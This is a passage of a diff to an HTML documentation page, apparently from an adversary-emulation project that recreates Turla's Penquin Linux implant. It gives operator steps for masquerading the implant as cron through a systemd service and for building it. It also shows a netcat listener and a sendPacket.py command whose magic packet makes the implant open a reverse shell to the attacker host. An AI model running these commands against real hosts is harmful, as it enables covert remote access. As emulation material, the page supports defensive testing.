was unclear on the series of events between Penquin’s initial execution and the execution of <code v-pre>cron</code>. To address this gap, Red Team developers hypothesized the below process tree was the objective of deploying <code v-pre>cron</code>, <a href="https://attack.mitre.org/techniques/T1036/" class="outbound" target="_blank"><span>Masquerading</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a> Penquin as real cron. In order to provide this process tree, we leveraged the <a href="https://attack.mitre.org/techniques/T1543/002/" class="outbound" target="_blank"><span>Create or Modify System Process: Systemd Service</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a> technique to execute Penquin.</p>
+<h3 id="context-for-implementation-of-cron">Context for Implementation of cron</h3>
+<p>Based on the <a href="https://www.leonardo.com/documents/20142/10868623/Malware+Technical+Insight+_Turla+%E2%80%9CPenquin_x64%E2%80%9D.pdf" class="outbound" target="_blank"><span>Leonardo Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a> and <a href="https://www.youtube.com/watch?v=JXsjRUxx47E&amp;t=647s" class="outbound" target="_blank"><span>Presentation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, Penquin deploys a legitimate version of the Linux utility <code translate="no" v-pre>cron</code> and executes <code translate="no" v-pre>cron</code> as a child process of Penquin. However, reporting was unclear on the series of events between Penquin’s initial execution and the execution of <code translate="no" v-pre>cron</code>. To address this gap, Red Team developers hypothesized the below process tree was the objective of deploying <code translate="no" v-pre>cron</code>, <a href="https://attack.mitre.org/techniques/T1036/" class="outbound" target="_blank"><span>Masquerading</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a> Penquin as real cron. In order to provide this process tree, we leveraged the <a href="https://attack.mitre.org/techniques/T1543/002/" class="outbound" target="_blank"><span>Create or Modify System Process: Systemd Service</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a> technique to execute Penquin.</p>
 </blockquote>
 <p><strong>Target Process Tree</strong></p>
 <div class="codeblock-wrapper"><doc-codeblock>
@@ -318,11 +292,12 @@ Main PID: 88494 (cron)
 </doc-codeblock></div>
  <br/>
 </li>
-<li><p>Verify the socket is actively listening.</p>
+<li>
+<p>Verify the socket is actively listening.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">ss -l -a -n -p | grep &quot;cron&quot;</code></pre>
 </doc-codeblock></div>
-<p><code v-pre>p_raw</code> is where our evil cron is listening.</p>
+<p><code translate="no" v-pre>p_raw</code> is where our evil cron is listening.</p>
 <p>Results should look like...</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">p_raw   UNCONN  0   0   *:eth0  *   users:((&quot;cron&quot;,pid=1071197,fd=3))</code></pre>
@@ -331,92 +306,73 @@ Main PID: 88494 (cron)
 </ol>
 <br/>
 <br/>
-<doc-anchor-target id="activation-packet-aka-magic-packet">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#activation-packet-aka-magic-packet">#</doc-anchor-trigger>
-        <span>Activation Packet (AKA Magic Packet)</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="activation-packet-aka-magic-packet">Activation Packet (AKA Magic Packet)</h2>
 <hr>
-<doc-anchor-target id="on-attacker-host">
-    <h4>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#on-attacker-host">#</doc-anchor-trigger>
-        <span>On Attacker Host</span>
-    </h4>
-</doc-anchor-target>
+<h4 id="on-attacker-host">On Attacker Host</h4>
 <p>These steps assume sniff.c(compiled) is already running on the victim host. On the attacker host, start a listener and execute this script. This script sends a crafted packet to the victim host activating a reverse shell connecting to the listener.</p>
 <ol>
-<li><p>Install all <a href="requirements.txt">requirements</a></p>
+<li>
+<p>Install all <a href="requirements.txt">requirements</a></p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">pip install -r requirements.txt</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>In a terminal window, set up a <code v-pre>netcat</code> listener. Using <code v-pre>8081</code> ensures we are not conflicting with other listeners in this scenario.</p>
+<li>
+<p>In a terminal window, set up a <code translate="no" v-pre>netcat</code> listener. Using <code translate="no" v-pre>8081</code> ensures we are not conflicting with other listeners in this scenario.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">nc -lvvp 8081</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Open a second terminal window and navigate to the <code v-pre>/turla/Resources/Penquin</code> directory. Execute the <code v-pre>sendPacket.py</code> script. Update IPs/ports as needed - Penquin currently sniffs on all ports on the victim machine for the magic packet. Port <code v-pre>8080</code> is used based on <a href="https://lab52.io/blog/looking-for-penquins-in-the-wild/" class="outbound" target="_blank"><span>Lab52&#x27;s report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>.</p>
+<li>
+<p>Open a second terminal window and navigate to the <code translate="no" v-pre>/turla/Resources/Penquin</code> directory. Execute the <code translate="no" v-pre>sendPacket.py</code> script. Update IPs/ports as needed - Penquin currently sniffs on all ports on the victim machine for the magic packet. Port <code translate="no" v-pre>8080</code> is used based on <a href="https://lab52.io/blog/looking-for-penquins-in-the-wild/" class="outbound" target="_blank"><span>Lab52&#x27;s report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">sudo -E python3 sendPacket.py --handler_ip 10.0.2.8 --handler_port 8081 --target_ip 10.0.1.6 --target_port 8080 --payload_type base64</code></pre>
 </doc-codeblock></div>
 </li>
-<li>You will see the packet info in the terminal screen + the hexdump of the packet. The terminal output <code v-pre>Sent 1 packets</code> confirms the packet was successfully sent.</li>
-<li>Check the terminal window with the netcat listener, the reverse shell should be running inside the victim&#x27;s <code v-pre>/root</code> directory.</li>
+<li>You will see the packet info in the terminal screen + the hexdump of the packet. The terminal output <code translate="no" v-pre>Sent 1 packets</code> confirms the packet was successfully sent.</li>
+<li>Check the terminal window with the netcat listener, the reverse shell should be running inside the victim&#x27;s <code translate="no" v-pre>/root</code> directory.</li>
 </ol>
 <blockquote>
-<doc-anchor-target id="magic-packet-context">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#magic-packet-context">#</doc-anchor-trigger>
-        <span>Magic Packet Context</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="magic-packet-context">Magic Packet Context</h3>
 <ul>
-<li>Make sure that the ipaddress inside the python file is correct. The default configuration will trigger the reverse shell to localhost (127.0.0.1) on port 6792. This can be changed by specifying a custom hander IP address using <code v-pre>--handler_ip &lt;IP Address&gt;</code> and the port can be changed using <code v-pre>--handler_port &lt;port&gt;</code>. The target where the penguin implant resides can be set using <code v-pre>--target_ip &lt;IP Address&gt;</code> and the port can be adjusted using <code v-pre>--target_port &lt;port&gt;</code>.</li>
-<li>The penguin implant currently only supports plain text base64 encoded payloads. This can be set in the packet generator using <code v-pre>--payload_type base64</code> alternatively, an AES encrypted payload can be sent using <code v-pre>--payload_type aes</code>.</li>
+<li>Make sure that the ipaddress inside the python file is correct. The default configuration will trigger the reverse shell to localhost (127.0.0.1) on port 6792. This can be changed by specifying a custom hander IP address using <code translate="no" v-pre>--handler_ip &lt;IP Address&gt;</code> and the port can be changed using <code translate="no" v-pre>--handler_port &lt;port&gt;</code>. The target where the penguin implant resides can be set using <code translate="no" v-pre>--target_ip &lt;IP Address&gt;</code> and the port can be adjusted using <code translate="no" v-pre>--target_port &lt;port&gt;</code>.</li>
+<li>The penguin implant currently only supports plain text base64 encoded payloads. This can be set in the packet generator using <code translate="no" v-pre>--payload_type base64</code> alternatively, an AES encrypted payload can be sent using <code translate="no" v-pre>--payload_type aes</code>.</li>
 </ul>
 </blockquote>
 <br/>
 <br/>
-<doc-anchor-target id="build-instructions">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#build-instructions">#</doc-anchor-trigger>
-        <span>Build Instructions</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="build-instructions">Build Instructions</h2>
 <hr>
-<doc-anchor-target id="requirements">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#requirements">#</doc-anchor-trigger>
-        <span>Requirements</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="requirements">Requirements</h3>
 <p>The following must be installed on the Ubuntu dev host:</p>
 <ul>
-<li><code v-pre>build-essential</code></li>
-<li><code v-pre>libpcap-dev</code></li>
-<li>Ensure the <code v-pre>GCC</code> version is compatible between build host &amp; victim host</li>
+<li><code translate="no" v-pre>build-essential</code></li>
+<li><code translate="no" v-pre>libpcap-dev</code></li>
+<li>Ensure the <code translate="no" v-pre>GCC</code> version is compatible between build host &amp; victim host</li>
 </ul>
 <p>Summary of Build Process</p>
 <ol>
 <li>Compile the sniffer into a binary</li>
-<li>Convert the sniffer binary into a header file using <code v-pre>xxd</code></li>
-<li>Add <code v-pre>extern</code> to variables contained in the header file</li>
-<li>compile <code v-pre>penquin</code> program with the header file containing the sniffer binary</li>
+<li>Convert the sniffer binary into a header file using <code translate="no" v-pre>xxd</code></li>
+<li>Add <code translate="no" v-pre>extern</code> to variables contained in the header file</li>
+<li>compile <code translate="no" v-pre>penquin</code> program with the header file containing the sniffer binary</li>
 </ol>
 <br/>
 <ol>
-<li><p>Navigate to the <code v-pre>/Resources/Penquin/</code> folder</p>
+<li>
+<p>Navigate to the <code translate="no" v-pre>/Resources/Penquin/</code> folder</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /Resources/Penquin/</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Verify the <code v-pre>build_Penquin.sh</code> exists in the folder with executable permissions.</p>
+<li>
+<p>Verify the <code translate="no" v-pre>build_Penquin.sh</code> exists in the folder with executable permissions.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">ls -lart build_Penquin.sh</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Execute the build script (<a href="build_penquin.sh">build_Penquin.sh</a>).</p>
+<li>
+<p>Execute the build script (<a href="build_penquin.sh">build_Penquin.sh</a>).</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./build_Penquin.sh</code></pre>
 </doc-codeblock></div>
@@ -457,46 +413,45 @@ Clean up complete
 PATH to binary: /path/to/Penquin/binary/hsperfdata</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Verify the Penquin binary is present. The binary location is provided in the last line of the terminal output.</p>
+<li>
+<p>Verify the Penquin binary is present. The binary location is provided in the last line of the terminal output.</p>
 </li>
 </ol>
-<p>Context on <code v-pre>cron</code> utility usage: Based on <a href="http://www.muppetlabs.com/%7Ebreadbox/software/tiny/teensy.html" class="outbound" target="_blank"><span>reference article</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>.</p>
+<p>Context on <code translate="no" v-pre>cron</code> utility usage: Based on <a href="http://www.muppetlabs.com/%7Ebreadbox/software/tiny/teensy.html" class="outbound" target="_blank"><span>reference article</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>.</p>
 <ul>
-<li><code v-pre>-s</code> = <code v-pre>gcc</code>&#x27;s version of the <code v-pre>strip</code> command</li>
-<li><code v-pre>-O3</code>= optimizes the code</li>
-<li><code v-pre>-o</code> = names the output file (default is a.out)</li>
-<li><code v-pre>-lpcap</code> = is used to statically link the lpcap library - this is consistent with CTI reporting in the <a href="https://www.leonardo.com/documents/20142/10868623/Malware+Technical+Insight+_Turla+%E2%80%9CPenquin_x64%E2%80%9D.pdf" class="outbound" target="_blank"><span>Leonardo Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>.</li>
+<li><code translate="no" v-pre>-s</code> = <code translate="no" v-pre>gcc</code>&#x27;s version of the <code translate="no" v-pre>strip</code> command</li>
+<li><code translate="no" v-pre>-O3</code>= optimizes the code</li>
+<li><code translate="no" v-pre>-o</code> = names the output file (default is a.out)</li>
+<li><code translate="no" v-pre>-lpcap</code> = is used to statically link the lpcap library - this is consistent with CTI reporting in the <a href="https://www.leonardo.com/documents/20142/10868623/Malware+Technical+Insight+_Turla+%E2%80%9CPenquin_x64%E2%80%9D.pdf" class="outbound" target="_blank"><span>Leonardo Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>.</li>
 </ul>
 <p>Binary is now ready for deployment in operations. Continue to next section if only testing execution locally.</p>
 <br/>
 <br/>
-<doc-anchor-target id="testing">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#testing">#</doc-anchor-trigger>
-        <span>Testing</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="testing">Testing</h2>
 <hr>
 <p>This assumes the build script (<a href="build_penquin.sh">build_Penquin.sh</a>) has been executed with the resulting binaries in the folder.
 Summary of testing process</p>
 <ul>
-<li>Moves <code v-pre>penquin</code> to <code v-pre>/root/</code> folder</li>
-<li>Executes <code v-pre>penquin</code></li>
-<li>Verifies<code v-pre>penquin</code> was executed as expected</li>
-<li>Requires <code v-pre>sudo</code> privileges to execute</li>
+<li>Moves <code translate="no" v-pre>penquin</code> to <code translate="no" v-pre>/root/</code> folder</li>
+<li>Executes <code translate="no" v-pre>penquin</code></li>
+<li>Verifies<code translate="no" v-pre>penquin</code> was executed as expected</li>
+<li>Requires <code translate="no" v-pre>sudo</code> privileges to execute</li>
 </ul>
 <ol>
-<li><p>Navigate to the <code v-pre>/Resources/Penquin/</code> folder</p>
+<li>
+<p>Navigate to the <code translate="no" v-pre>/Resources/Penquin/</code> folder</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /Resources/Penquin/</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Verify the <code v-pre>execution_penquin_test.sh</code> exists in the folder with executable permissions.</p>
+<li>
+<p>Verify the <code translate="no" v-pre>execution_penquin_test.sh</code> exists in the folder with executable permissions.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">ls -lart execution_penquin_test.sh</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Run the following command on the victim host</p>
+<li>
+<p>Run the following command on the victim host</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">sudo ./execution_penquin_test.sh</code></pre>
 </doc-codeblock></div>
@@ -537,32 +492,30 @@ Test 4 Success! A raw socket is running with cron active
 </ol>
 <br/>
 <br/>
-<doc-anchor-target id="cleanup-instructions">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#cleanup-instructions">#</doc-anchor-trigger>
-        <span>Cleanup Instructions</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="cleanup-instructions">Cleanup Instructions</h2>
 <hr>
 <p>Summary of clean up process:</p>
 <ul>
 <li>Removes all files dropped to disk</li>
-<li>Kills all processes associated with our cron service in <code v-pre>/usr/bin/</code></li>
-<li>Reloads the cron service back to it&#x27;s original state operating from <code v-pre>/usr/sbin</code></li>
-<li>Requires <code v-pre>sudo</code> privileges</li>
+<li>Kills all processes associated with our cron service in <code translate="no" v-pre>/usr/bin/</code></li>
+<li>Reloads the cron service back to it&#x27;s original state operating from <code translate="no" v-pre>/usr/sbin</code></li>
+<li>Requires <code translate="no" v-pre>sudo</code> privileges</li>
 </ul>
 <ol>
-<li><p>Navigate to the <code v-pre>/Resources/cleanup/Penquin/</code> folder</p>
+<li>
+<p>Navigate to the <code translate="no" v-pre>/Resources/cleanup/Penquin/</code> folder</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /Resources/cleanup/Penquin/</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>Verify the cleanup_penquin.sh exists in the folder with executable permissions.</p>
+<li>
+<p>Verify the cleanup_penquin.sh exists in the folder with executable permissions.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">ls -lart cleanup_penquin.sh</code></pre>
 </doc-codeblock></div>
 </li>
-<li><p>With <code v-pre>sudo</code>, Execute the following command in the <code v-pre>/Resources/cleanup/Penquin/</code> folder.</p>
+<li>
+<p>With <code translate="no" v-pre>sudo</code>, Execute the following command in the <code translate="no" v-pre>/Resources/cleanup/Penquin/</code> folder.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">sudo ./clean_penquin.sh</code></pre>
 </doc-codeblock></div>
@@ -599,59 +552,42 @@ cron is running
 </doc-codeblock></div>
 <br/>
 <br/>
-<doc-anchor-target id="misc">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#misc">#</doc-anchor-trigger>
-        <span>Misc</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="misc">Misc</h2>
 <hr>
-<doc-anchor-target id="cti-evidence">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#cti-evidence">#</doc-anchor-trigger>
-        <span>CTI Evidence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="cti-evidence">CTI Evidence</h3>
 <ul>
-<li><a href="https://www.leonardo.com/documents/20142/10868623/Malware+Technical+Insight+_Turla+%E2%80%9CPenquin_x64%E2%80%9D.pdf" class="outbound" target="_blank"><span>Leonardo Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li>Other projects (cd00r.c &amp; LOKI2) referenced in the <a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2018/03/07180251/Penquins_Moonlit_Maze_PDF_eng.pdf" class="outbound" target="_blank"><span>Kaspersky - Penquins Moonlit Maze Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://www.youtube.com/watch?v=JXsjRUxx47E&amp;t=647s" class="outbound" target="_blank"><span>Leonardo Presentation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
